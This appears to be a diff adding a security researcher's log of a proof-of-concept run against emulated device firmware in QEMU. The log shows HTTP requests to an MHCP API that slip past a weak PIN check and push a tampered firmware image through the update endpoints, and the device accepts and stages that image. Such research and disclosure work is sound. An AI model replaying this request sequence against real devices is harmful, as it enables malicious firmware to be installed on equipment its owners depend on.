@@ -1,0 +1,31 @@
+$ cd <report_dir> && B0613_WLAN_STATE=0x14 FINISH=1 python _work/emu_run.py poc6 poc_full
+$ qemu-system-arm -M netduinoplus2 -cpu cortex-m4 -accel tcg -nic none -display none \
+    -monitor none -qmp stdio -S -no-reboot -no-shutdown \
+    -kernel _work/reset.bin -device loader,file=_work/bank1.bin,addr=0x08010000,force-raw=on \
+    -plugin _work/board2.so,mode=final \
+    -netdev user,id=lan0,restrict=on,ipv6=off,net=192.168.0.0/24,dhcpstart=192.168.0.100, \
+hostfwd=tcp:127.0.0.1:34171-192.168.0.100:80,hostfwd=tcp:127.0.0.1:50899-192.168.0.100:25000 \
+    -netdev hubport,id=n0,hubid=0,netdev=lan0 -netdev socket,id=cable,fd=4 \
+    -netdev hubport,id=n1,hubid=0,netdev=cable \
+    -serial file:<run>/uart{1..8}.log -d cpu_reset,in_asm,int,guest_errors,unimp
+# (qemu pid 78244, host port 50899 -> guest 192.168.0.100:25000; listeners up after 14.7 s)
+
+a1          GET  /MHCP/1.1/QSInfo?Pin=1234              HTTP/1.1 403 Forbidden
+a2          GET  /MHCP/1.1/QSInfo?Date=1  (no Pin param HTTP/1.1 403 Forbidden
+a3_1111     GET  /MHCP/1.1/QSInfo?Pin=1111              HTTP/1.1 200 OK  {"HMHW":"","HMSW":"0.000","HMTP":"-","HMIO":"0000","HMTI":0,"HMTE":0,"HMES":"0000"," ...
+a3_999999   GET  /MHCP/1.1/QSInfo?Pin=999999            HTTP/1.1 200 OK  {"HMHW":"","HMSW":"0.000","HMTP":"-","HMIO":"0000","HMTI":0,"HMTE":0,"HMES":"0000"," ...
+a3_12345678 GET  /MHCP/1.1/QSInfo?Pin=12345678          HTTP/1.1 200 OK  {"HMHW":"","HMSW":"0.000","HMTP":"-","HMIO":"0000","HMTI":0,"HMTE":0,"HMES":"0000"," ...
+b1          GET  /MHCP/1.0/ValidateSWUpdate?Pin=1234567 HTTP/1.1 200 OK  {"SWStatus":"Not validated"}
+b2          GET  /MHCP/1.0/InitSWUpdate?Pin=12345678    HTTP/1.1 200 OK  {"SWStatus":"OK"}
+c_0000      POST /MHCP/1.0/SendSWBlock?Pin=12345678     HTTP/1.1 200 OK
+c_3080      POST /MHCP/1.0/SendSWBlock?Pin=12345678     HTTP/1.1 200 OK
+d1          GET  /MHCP/1.0/ValidateSWUpdate?Pin=1234567 HTTP/1.1 200 OK  {"SWStatus":"OK"}
+e1          GET  /MHCP/1.0/FinishSWUpdate?Pin=12345678  HTTP/1.1 200 OK  {"SWStatus":"OK"}
+    SendSWBlock: 3081 of 3081 blocks, 0 failed, 19.3 s
+    QMP pmemsave 0x60000000: staged NOR bank 0 == tampered image -> True
+
+# serial console (UART5) of the same VM, after InitSWUpdate:
+Erasing Flash sector 60000000 .. 601E0000 (16 x 128 KiB)
+Successfully verified firmware image. Set flag and restart.
+HC3MAIN: Shutdown complete.
+PERFORMING SOFTWARE RESET!
